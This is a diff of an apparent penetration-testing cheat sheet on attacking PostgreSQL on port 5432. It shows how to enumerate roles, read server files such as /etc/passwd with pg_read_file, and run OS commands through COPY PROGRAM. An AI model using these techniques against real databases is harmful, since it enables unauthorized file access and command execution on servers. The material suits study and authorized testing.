@@ -1,6 +1,6 @@
 ---
-title: "PostgreSQL Cheat Sheet: Roles, File Access and COPY PROGRAM"
-description: "PostgreSQL roles, database queries, server-file access and command execution with COPY PROGRAM."
+title: "5432 - PostgreSQL"
+description: "Roles, database contents, server-file reads and COPY PROGRAM execution."
 icon: database
 layout:
   width: default
@@ -17,32 +17,25 @@ layout:
   tags:
     visible: false
 ---
-# PostgreSQL
+
+# 5432 - PostgreSQL
 
 <p><i class="fa-database" style="color:blue;">:database:</i> <strong>5432/TCP</strong></p>
 
-**Port details:** 5432/TCP; configurable
+<details open>
 
-## Quick start
+<summary>Connect and enumerate</summary>
 
-{% code title="Connect to an existing database with a password prompt" overflow="wrap" %}
+{% code title="Connect to an existing database" overflow="wrap" %}
 ```bash
 TARGET=192.0.2.10
-PORT=5432
 USER=analyst
 
-psql "host=$TARGET port=$PORT user=$USER dbname=postgres" -W
+psql "host=$TARGET port=5432 user=$USER dbname=postgres" -W
 ```
 {% endcode %}
 
-
-<details open>
-
-<summary>Identity, roles and database contents</summary>
-
-Superusers may have capabilities without explicit role membership. Inheritance, SET ROLE and direct function grants also affect effective permissions.
-
-{% code title="psql console: list databases, roles and tables" overflow="wrap" %}
+{% code title="List databases, roles and tables in psql" overflow="wrap" %}
 ```text
 \conninfo
 \l
@@ -52,9 +45,9 @@ Superusers may have capabilities without explicit role membership. Inheritance, 
 ```
 {% endcode %}
 
-{% code title="SQL: inspect identity and dangerous role membership" overflow="wrap" %}
+{% code title="Check the SQL identity and server capabilities" overflow="wrap" %}
 ```sql
-SELECT version(), current_user, session_user;
+SELECT current_user, session_user;
 SELECT rolname, rolsuper FROM pg_roles WHERE rolname = current_user;
 SELECT pg_has_role(current_user, 'pg_read_server_files', 'MEMBER') AS file_read,
        pg_has_role(current_user, 'pg_execute_server_program', 'MEMBER') AS program_exec;
@@ -65,34 +58,23 @@ SELECT pg_has_role(current_user, 'pg_read_server_files', 'MEMBER') AS file_read,
 
 <details open>
 
-<summary>Read files from the database server</summary>
+<summary>Server-side file read</summary>
 
-Server-file reads require applicable privileges, function rights, an allowed path and OS access. SQL COPY reads on the server; psql `\copy` reads on the client. COPY parses data and is not an arbitrary binary-file reader.
-
-{% code title="SQL: read a bounded part of a text file" overflow="wrap" %}
+{% code title="Read a bounded part of a text file" overflow="wrap" %}
 ```sql
 SELECT pg_read_file('/etc/passwd', 0, 4096);
 ```
 {% endcode %}
 
-{% code title="SQL: alternate file read through COPY" overflow="wrap" %}
-```sql
-CREATE TEMP TABLE audit_file(line text);
-COPY audit_file FROM '/etc/passwd';
-SELECT * FROM audit_file;
-DROP TABLE audit_file;
-```
-{% endcode %}
+Requires applicable function, path and OS permissions. Role inheritance, SET ROLE and superuser status affect effective access.
 
 </details>
 
 <details open>
 
-<summary>Command execution with COPY PROGRAM</summary>
+<summary>Command execution</summary>
 
-COPY PROGRAM needs superuser or effective pg_execute_server_program rights plus table permissions. It runs as the database OS account. Adapt `id` to the server OS and drop only this temporary test table.
-
-{% code title="SQL: run id and retrieve its output" overflow="wrap" %}
+{% code title="Execute id and retrieve the output" overflow="wrap" %}
 ```sql
 CREATE TEMP TABLE audit_exec(output text);
 COPY audit_exec FROM PROGRAM 'id';
@@ -101,19 +83,6 @@ DROP TABLE audit_exec;
 ```
 {% endcode %}
 
+Needs superuser or effective pg_execute_server_program rights and table permissions. The command runs as the database OS account.
+
 </details>
-
-## Troubleshooting
-
-| Symptom | Check next |
-| --- | --- |
-| no pg_hba.conf entry | Check source-address policy, database/user combination and TLS requirements. |
-| Database does not exist | Specify a discovered database explicitly; psql otherwise often chooses the username. |
-| Must be superuser or have a server role | The login lacks that file/program capability; continue with accessible data rather than assuming RCE. |
-
-## References and next steps
-
-- [PostgreSQL COPY privileges and server-side behavior](https://www.postgresql.org/docs/current/sql-copy.html)
-- [PostgreSQL file-access functions](https://www.postgresql.org/docs/current/functions-admin.html#FUNCTIONS-ADMIN-GENFILE)
-- [psql connection and meta-commands](https://www.postgresql.org/docs/current/app-psql.html)
-- [COPY PROGRAM: Toolbox](../hackthebox/windows-easy/toolbox-hackthebox-writeup.md)
